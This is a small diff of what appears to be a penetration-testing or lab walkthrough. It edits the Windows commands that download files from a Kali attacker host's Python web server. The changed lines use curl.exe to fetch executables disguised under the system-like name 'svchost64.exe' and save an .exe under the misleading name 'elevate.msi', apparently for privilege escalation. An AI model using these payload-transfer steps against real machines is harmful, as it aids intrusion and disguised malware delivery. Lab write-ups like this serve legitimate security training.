@@ -104,8 +104,8 @@ python3 -m http.server 8000
 
 Then on windows 
 ```
-curl.exe http://<KALI_IP>:8000/svchost.exe -o svchost64.exe
-curl.exe http://<KALI_IP>:8000/missing.exe -o elevate.msi
+curl.exe http://<KALI_IP>:8000/svchost64.exe -o svchost64.exe
+curl.exe http://<KALI_IP>:8000/elevate.exe -o elevate.msi
 
 ```
 
